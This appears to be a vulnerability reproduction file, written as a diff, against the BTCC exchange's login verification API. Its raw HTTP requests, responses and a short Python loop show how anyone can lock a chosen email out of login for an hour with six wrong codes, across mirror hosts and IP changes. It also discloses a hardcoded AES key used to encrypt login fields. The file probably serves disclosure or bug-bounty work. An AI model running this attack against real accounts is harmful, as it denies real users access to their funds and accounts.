@@ -1,0 +1,87 @@
+# BTCC /v2/common/validateCode 匿名错误计数 → 按邮箱锁定（50026）
+# 复现基线（2026-11-18 实测）：阈值 = 5 次错码，第 6 次起锁 1 小时。
+# 四个前端镜像（kol / www / h5 / vip）共享计数器；换出口 IP 无效；仅 +tag 子地址独立。
+
+### 0) 入口指纹（可选）
+GET /v2/common/getFoolCaptcha HTTP/1.1
+Host: www.btcc.com
+# 返回 GeeTest v4 captchaId（发码才需要；validateCode 提交阶段不需要）
+
+### 1) 计数与阈值
+POST /v2/common/validateCode HTTP/1.1
+Host: kol.btcc.com
+Content-Type: application/json
+Content-Length: 78
+
+{"validateType":"LOGIN","phoneOrEmail":"victim@example.com","code":"0001","lang":"en-US"}
+
+# 第 1～5 次（每次间隔 >= 4s 便于观察，实际更快也会计数）
+HTTP/1.1 200
+{"code":"OK","msg":"成功","data":false,"ok":true}
+
+# 第 6 次起（validateType=OPEN_ACCOUNT 同）
+HTTP/1.1 200
+{"code":"50026","msg":"验证码验证错误次数过多，请一小时后再试","data":null,"ok":false}
+
+### 2) 对照 A：同入口换未锁定邮箱 → 正常
+POST /v2/common/validateCode HTTP/1.1
+Host: kol.btcc.com
+Content-Type: application/json
+
+{"validateType":"LOGIN","phoneOrEmail":"another@example.com","code":"0001","lang":"en-US"}
+
+HTTP/1.1 200
+{"code":"OK","msg":"成功","data":false,"ok":true}
+
+### 3) 对照 B：换出口 IP 重放已锁邮箱 → 仍锁
+# 平台代理分别 -FRA / -HEL / -KHI 三个出口，响应一致：
+HTTP/1.1 200
+{"code":"50026","msg":"验证码验证错误次数过多，请一小时后再试"}
+
+### 4) 对照 C：四台镜像同锁
+# 对 www.btcc.com / h5.btcc.com / vip.btcc.com / kol.btcc.com 均 POST 同一 body：
+HTTP/1.1 200
+{"code":"50026","msg":"验证码验证错误次数过多，请一小时后再试"}
+
+### 5) 对照 D：归一化与子地址
+# 大写、首尾空格变体仍锁（服务端归一化后同一 key）
+{"phoneOrEmail":"VICTIM@EXAMPLE.COM"}  -> 50026
+{"phoneOrEmail":" victim@example.com "} -> 50026
+# +tag 子地址是新 key
+{"phoneOrEmail":"victim+t1@example.com"} -> OK / data:false
+
+### 6) 旁证：锁不阻断发码（需先取合法 GeeTest v4 票据）
+POST /v2/common/sendOptCode HTTP/1.1
+Host: kol.btcc.com
+Content-Type: application/json
+
+{"codeType":"EMAIL","validateType":"OPEN_ACCOUNT","email":"victim@example.com","validate":"<fresh GeeTest v4 ticket>","lang":"en_US"}
+
+HTTP/1.1 200
+{"code":"OK","msg":"成功","data":null,"ok":true}
+
+### 7) 危害闭环：锁定态下登录不做口令校验
+# uuid = AES-128-ECB(邮箱, key="GTS2BTCCLOGIN123") 的 hex；password 同法加密任意口令
+POST /v2/user/authcenter/login HTTP/1.1
+Host: kol.btcc.com
+Content-Type: application/json
+uuid: <AES128ECB_HEX(email)>
+
+{"username":"victim@example.com","password":"<AES128ECB_HEX(任意口令)>"}
+
+# 未锁定：HTTP 200 {"code":"10018","msg":"验证码错误"}
+# 锁定  ：HTTP 200 {"code":"50026","msg":"验证码验证错误次数过多，请一小时后再试"}
+# 任意口令在锁定态都是 50026 → 锁检查先于口令校验，正确密码同样无法登录。
+
+### 8) 时序判据（真实账号旁证，未制造额外失败）
+# 02:36:47 / 02:36:58 锁定 → 02:48 换出口 -FRA 仍 50026 → 12:04:20 解锁后同一请求返回 10018
+# ⇒ 锁定时长约 1 小时，且与出口 IP 无关。
+
+# --- 最小 Python 版 ---
+# import requests, json
+# S = requests.Session(); S.trust_env = False
+# u = "https://kol.btcc.com/v2/common/validateCode"
+# for i in range(1, 8):
+#     r = S.post(u, json={"validateType":"LOGIN","phoneOrEmail":"victim@example.com",
+#                         "code":"%04d" % i, "lang":"en-US"}, timeout=15)
+#     print(i, r.json())   # 前 5 次 OK，第 6 次 50026
